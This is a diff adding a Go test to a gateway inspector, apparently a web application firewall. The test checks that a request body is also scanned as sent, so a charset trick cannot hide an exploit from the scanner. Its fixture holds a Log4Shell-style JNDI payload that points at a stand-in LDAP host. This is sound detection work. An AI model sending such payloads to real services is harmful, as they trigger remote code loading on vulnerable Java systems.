@@ -134,3 +134,21 @@ func BenchmarkCheckEmergencyRawPass(b *testing.B) {
 		}
 	}
 }
+
+// adr: 20261202210153 amendment 9 — a body the gateway decoded is also
+// scanned as sent: an app that ignores the declared charset or coding
+// parses those bytes, so decoding alone would hide an ASCII exploit sent
+// with charset=utf-16le.
+func TestCheckEmergencyScoresSentBody(t *testing.T) {
+	i := libraryInspector(t)
+	s := jsonSample("/api", "{\"x\":\"\u6b7b\u5b57\"}") // what the decoding read
+	s.SentBody = []byte(`{"x":"${jndi:ldap://x/a}"}`)
+	res := i.CheckEmergency(s, nil)
+	if len(res.Matches) != 1 || res.Matches[0].ID != "GM-0001" {
+		t.Fatalf("matches %+v, want GM-0001 from the body as sent", res.Matches)
+	}
+	s.SentBody = []byte(`{"x":"fine"}`)
+	if res := i.CheckEmergency(s, nil); len(res.Matches) != 0 {
+		t.Fatalf("benign body as sent matched %+v", res.Matches)
+	}
+}
